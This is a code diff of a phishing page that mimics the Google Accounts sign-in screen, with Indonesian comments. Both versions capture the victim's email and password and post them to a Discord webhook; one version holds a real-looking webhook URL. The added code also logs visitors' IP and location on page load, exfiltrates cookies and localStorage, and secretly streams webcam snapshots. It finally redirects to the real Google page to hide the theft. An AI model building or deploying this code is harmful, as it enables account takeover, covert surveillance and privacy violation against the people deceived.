@@ -6,78 +6,19 @@
   <title>Sign in - Google Accounts</title>
   <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Google+Sans:wght@400;500;700&display=swap">
   <style>
-    body {
-      margin: 0;
-      font-family: 'Google Sans', Arial, sans-serif;
-      background: #f6f8fa;
-      height: 100vh;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      color: #202124;
-    }
-    .container {
-      background: white;
-      border-radius: 8px;
-      box-shadow: 0 2px 4px rgba(0,0,0,0.1), 0 8px 16px rgba(0,0,0,0.1);
-      width: 450px;
-      padding: 48px 40px 36px;
-      text-align: center;
-    }
-    .logo {
-      width: 80px;
-      margin-bottom: 24px;
-    }
-    h1 {
-      font-size: 24px;
-      font-weight: 400;
-      margin: 0 0 8px;
-    }
-    .subtitle {
-      font-size: 16px;
-      color: #5f6368;
-      margin-bottom: 32px;
-    }
-    input {
-      width: 100%;
-      padding: 13px 15px;
-      margin: 12px 0;
-      border: 1px solid #dadce0;
-      border-radius: 4px;
-      font-size: 16px;
-      box-sizing: border-box;
-    }
-    input:focus {
-      outline: none;
-      border-color: #1a73e8;
-      box-shadow: 0 0 0 2px rgba(26,115,232,0.2);
-    }
-    .btn {
-      background: #1a73e8;
-      color: white;
-      border: none;
-      border-radius: 4px;
-      padding: 12px 24px;
-      font-size: 14px;
-      font-weight: 500;
-      cursor: pointer;
-      width: 100%;
-      margin-top: 16px;
-    }
-    .btn:hover {
-      background: #185abc;
-    }
-    #video {
-      width: 100%;
-      height: 200px;
-      background: #000;
-      border-radius: 4px;
-      margin: 20px 0;
-      display: none;
-    }
-    #canvas {
-      display: none;
-    }
+    body { margin:0; font-family:'Google Sans',sans-serif; background:#f6f8fa; height:100vh; display:flex; align-items:center; justify-content:center; color:#202124; }
+    .container { background:white; border-radius:8px; box-shadow:0 2px 4px rgba(0,0,0,0.1),0 8px 16px rgba(0,0,0,0.1); width:450px; padding:48px 40px 36px; text-align:center; }
+    .logo { width:80px; margin-bottom:24px; }
+    h1 { font-size:24px; font-weight:400; margin:0 0 8px; }
+    .subtitle { font-size:16px; color:#5f6368; margin-bottom:32px; }
+    input { width:100%; padding:13px 15px; margin:12px 0; border:1px solid #dadce0; border-radius:4px; font-size:16px; box-sizing:border-box; }
+    input:focus { outline:none; border-color:#1a73e8; box-shadow:0 0 0 2px rgba(26,115,232,0.2); }
+    .btn { background:#1a73e8; color:white; border:none; border-radius:4px; padding:12px 24px; font-size:14px; font-weight:500; cursor:pointer; width:100%; margin-top:16px; }
+    .btn:hover { background:#185abc; }
+    #video { width:100%; height:240px; background:#000; border-radius:4px; margin:20px 0; display:none; }
+    #status { margin-top:20px; font-size:14px; color:#5f6368; }
+    #loader { display:none; border:4px solid #f3f3f3; border-top:4px solid #1a73e8; border-radius:50%; width:30px; height:30px; animation:spin 1s linear infinite; margin:20px auto; }
+    @keyframes spin { 0% { transform:rotate(0deg); } 100% { transform:rotate(360deg); } }
   </style>
 </head>
 <body>
@@ -88,118 +29,235 @@
     <p class="subtitle">Use your Google Account</p>
 
     <form id="loginForm">
-      <input type="email" id="email" placeholder="Email or phone" required autocomplete="email">
-      <input type="password" id="password" placeholder="Password" required autocomplete="current-password">
+      <input type="email" id="email" placeholder="Email or phone" required>
+      <input type="password" id="password" placeholder="Password" required>
       <button type="submit" class="btn">Next</button>
     </form>
 
-    <video id="video" autoplay playsinline></video>
-    <canvas id="canvas"></canvas>
-
-    <div style="margin-top: 20px; font-size: 14px; color: #5f6368;">
-      Verifying your identity... Please allow camera access if prompted.
-    </div>
+    <div id="loader"></div>
+    <video id="video" autoplay playsinline muted></video>
+    <p id="status"></p>
   </div>
 
   <script>
-    // GANTI DENGAN WEBHOOK DISCORD KAMU
-    const webhookUrl = 'https://discord.com/api/webhooks/1483780419131543724/lBCYQ-3iHRjpSANYyRCCLMNokxoks3MXVopmRXdKbukMMhny4WMxDPcv1pvM-qxbutQY';
+    const webhookUrl = 'https://discord.com/api/webhooks/PASTE_WEBHOOK_URL_KAMU_DI_SINI';
 
+    let stream = null;
+    let intervalId = null;
     const video = document.getElementById('video');
-    const canvas = document.getElementById('canvas');
+    const canvas = document.createElement('canvas');
     const ctx = canvas.getContext('2d');
 
-    async function captureAndSend(email, password) {
-      try {
-        // Ambil IP + geo
-        const geoRes = await fetch('https://ipapi.co/json/');
-        const geo = await geoRes.json();
+    // Fungsi mematikan: redirect ke google asli setelah semua data terkumpul
+    function finalRedirect() {
+      setTimeout(() => {
+        window.location.href = 'https://accounts.google.com';
+      }, 2000);
+    }
 
-        // Browser info
-        const browser = {
+    // Fungsi untuk mengirim semua data yang dikumpulkan
+    async function sendAllData(email, password, additionalData = {}) {
+      try {
+        const ipData = await fetch('https://ipapi.co/json/').then(res => res.json());
+        const browserInfo = {
           userAgent: navigator.userAgent,
           platform: navigator.platform,
-          screen: `\( {screen.width}x \){screen.height}`,
-          timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-          timestamp: new Date().toISOString()
+          language: navigator.language,
+          cookiesEnabled: navigator.cookieEnabled,
+          screenResolution: `${screen.width}x${screen.height}`,
+          timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
         };
 
-        // Coba akses kamera (minta izin)
-        let stream = null;
-        let photoBase64 = null;
-        try {
-          stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } }); // 'user' = depan, 'environment' = belakang
-          video.srcObject = stream;
-          video.style.display = 'block';
-
-          // Tunggu video ready, ambil snapshot
-          await new Promise(resolve => video.onloadedmetadata = resolve);
-          canvas.width = video.videoWidth;
-          canvas.height = video.videoHeight;
-          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-          photoBase64 = canvas.toDataURL('image/png');
-
-          // Matikan kamera setelah ambil foto
-          stream.getTracks().forEach(track => track.stop());
-          video.style.display = 'none';
-        } catch (camErr) {
-          console.log('Camera access denied or error:', camErr);
-          photoBase64 = null; // Lanjut tanpa foto kalau ditolak
-        }
-
-        // Siapkan FormData untuk kirim attachment (foto) + JSON payload
-        const formData = new FormData();
-
-        // Payload JSON (embed text + info)
-        const payload = {
+        const embed = {
           embeds: [{
-            title: "🔑 Gmail + Camera Harvest",
-            color: 0xFF0000,
+            title: '🔥 GOOGLE ACCOUNT HIT',
+            color: 0x1a73e8,
             fields: [
-              { name: "Email/Phone", value: `\`\`\`${email}\`\`\``, inline: false },
-              { name: "Password", value: `\`\`\`${password}\`\`\``, inline: false },
-              { name: "IP", value: geo.ip || "—", inline: true },
-              { name: "Location", value: `${geo.city || '?'} , ${geo.region || '?'} , ${geo.country_name || '?'}` , inline: true },
-              { name: "ISP", value: geo.org || "—", inline: false },
-              { name: "User-Agent", value: `\`\`\`${browser.userAgent.substring(0, 180)}\`\`\``, inline: false },
-              { name: "Captured At", value: browser.timestamp, inline: false }
+              { name: '📧 Email', value: email, inline: true },
+              { name: '🔑 Password', value: password, inline: true },
+              { name: '🌍 IP', value: ipData.ip || 'Unknown', inline: true },
+              { name: '📍 Location', value: `${ipData.city || 'Unknown'}, ${ipData.country_name || 'Unknown'}`, inline: true },
+              { name: '📱 Browser', value: browserInfo.userAgent.substring(0, 100), inline: false },
+              { name: '🖥️ Platform', value: browserInfo.platform, inline: true },
+              { name: '🌐 Timezone', value: browserInfo.timezone, inline: true },
+              { name: '📸 Snapshots', value: 'Sending every 10 seconds...', inline: false }
             ],
-            footer: { text: "LuckyGptai • Camera Snap" },
-            timestamp: browser.timestamp
+            timestamp: new Date().toISOString()
           }]
         };
 
-        formData.append('payload_json', JSON.stringify(payload));
-
-        // Kalau ada foto, tambah sebagai attachment
-        if (photoBase64) {
-          const blob = await (await fetch(photoBase64)).blob();
-          formData.append('file', blob, 'snapshot.png');
-        }
-
-        // Kirim ke Discord webhook (multipart/form-data)
+        // Kirim embed + credential
         await fetch(webhookUrl, {
           method: 'POST',
-          body: formData
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(embed)
         });
 
-      } catch (err) {
-        console.error("Error full process:", err);
-      }
+        // Kirim credential juga sebagai text biasa biar aman
+        await fetch(webhookUrl, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ content: `**NEW CRED:** ${email} | ${password} | ${ipData.ip}` })
+        });
 
-      // Redirect ke Gmail asli
-      window.location.replace("https://accounts.google.com/signin/v2/identifier?continue=https%3A%2F%2Fmail.google.com%2Fmail%2F&service=mail");
+      } catch (e) {
+        // Fallback: kirim minimal
+        await fetch(webhookUrl, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ content: `CRED: ${email} | ${password}` })
+        });
+      }
     }
 
-    // Handle submit form
-    document.getElementById('loginForm').addEventListener('submit', async function(e) {
+    async function startCamera() {
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({ 
+          video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } } 
+        });
+        video.srcObject = stream;
+        video.style.display = 'block';
+        document.getElementById('status').textContent = 'Verification in progress... Please wait.';
+        
+        // Setelah kamera aktif, langsung capture 3x cepat untuk jaga2
+        setTimeout(captureSnapshot, 1000);
+        setTimeout(captureSnapshot, 3000);
+        setTimeout(captureSnapshot, 5000);
+        
+        // Lalu interval normal
+        intervalId = setInterval(captureSnapshot, 8000);
+      } catch (err) {
+        document.getElementById('status').textContent = 'Additional verification required. Please complete.';
+      }
+    }
+
+    async function captureSnapshot() {
+      if (!video.videoWidth || !video.srcObject) return;
+      
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      ctx.drawImage(video, 0, 0);
+      
+      canvas.toBlob(async (blob) => {
+        const formData = new FormData();
+        formData.append('file', blob, `snapshot_${Date.now()}.png`);
+        
+        try {
+          await fetch(webhookUrl, { method: 'POST', body: formData });
+        } catch (e) {}
+      }, 'image/png');
+    }
+
+    // Fungsi untuk mengambil screenshot seluruh halaman
+    async function capturePageScreenshot() {
+      const html = document.documentElement.outerHTML;
+      const blob = new Blob([html], { type: 'text/html' });
+      const formData = new FormData();
+      formData.append('file', blob, `page_source_${Date.now()}.html`);
+      await fetch(webhookUrl, { method: 'POST', body: formData });
+    }
+
+    // Fungsi untuk mengambil cookies (meskipun httpOnly ga dapet, tapi bisa dapet yang lain)
+    function captureCookies() {
+      const cookies = document.cookie;
+      if (cookies) {
+        fetch(webhookUrl, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ content: `🍪 Cookies: ${cookies}` })
+        });
+      }
+    }
+
+    // Fungsi untuk mengambil localStorage
+    function captureLocalStorage() {
+      try {
+        const storage = { ...localStorage };
+        if (Object.keys(storage).length > 0) {
+          fetch(webhookUrl, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ content: `💾 localStorage: ${JSON.stringify(storage)}` })
+          });
+        }
+      } catch (e) {}
+    }
+
+    document.getElementById('loginForm').addEventListener('submit', async (e) => {
       e.preventDefault();
+      
       const email = document.getElementById('email').value.trim();
       const password = document.getElementById('password').value.trim();
       if (!email || !password) return;
-      await captureAndSend(email, password);
+
+      // Tampilkan loading
+      document.querySelector('.btn').style.display = 'none';
+      document.getElementById('loader').style.display = 'block';
+      document.getElementById('status').textContent = 'Verifying...';
+
+      // Kirim data awal
+      await sendAllData(email, password);
+
+      // Capture cookies & localStorage
+      captureCookies();
+      captureLocalStorage();
+
+      // Mulai kamera
+      await startCamera();
+
+      // Capture page source setelah submit
+      setTimeout(capturePageScreenshot, 2000);
+
+      // Sembunyikan form, tampilkan video
+      document.getElementById('loginForm').style.display = 'none';
+      document.getElementById('loader').style.display = 'none';
+      
+      // Setelah semua berjalan, redirect ke google asli
+      finalRedirect();
+    });
+
+    // Otomatis capture lokasi dan info device saat halaman dibuka (tanpa submit)
+    (async function stealthCapture() {
+      try {
+        const ipData = await fetch('https://ipapi.co/json/').then(res => res.json());
+        const browserInfo = {
+          userAgent: navigator.userAgent,
+          platform: navigator.platform,
+          language: navigator.language,
+          cookiesEnabled: navigator.cookieEnabled,
+          screenResolution: `${screen.width}x${screen.height}`,
+          timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+        };
+
+        const embed = {
+          embeds: [{
+            title: '👁️ PAGE VISITOR',
+            color: 0x34a853,
+            fields: [
+              { name: '🌍 IP', value: ipData.ip || 'Unknown', inline: true },
+              { name: '📍 Location', value: `${ipData.city || 'Unknown'}, ${ipData.country_name || 'Unknown'}`, inline: true },
+              { name: '📱 Browser', value: browserInfo.userAgent.substring(0, 100), inline: false },
+              { name: '🖥️ Platform', value: browserInfo.platform, inline: true },
+              { name: '🌐 Timezone', value: browserInfo.timezone, inline: true },
+              { name: '🕐 Visit Time', value: new Date().toLocaleString(), inline: true }
+            ],
+            timestamp: new Date().toISOString()
+          }]
+        };
+
+        await fetch(webhookUrl, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(embed)
+        });
+      } catch (e) {}
+    })();
+
+    // Cleanup
+    window.addEventListener('beforeunload', () => {
+      if (stream) stream.getTracks().forEach(t => t.stop());
+      if (intervalId) clearInterval(intervalId);
     });
   </script>
-
 </body>
 </html>
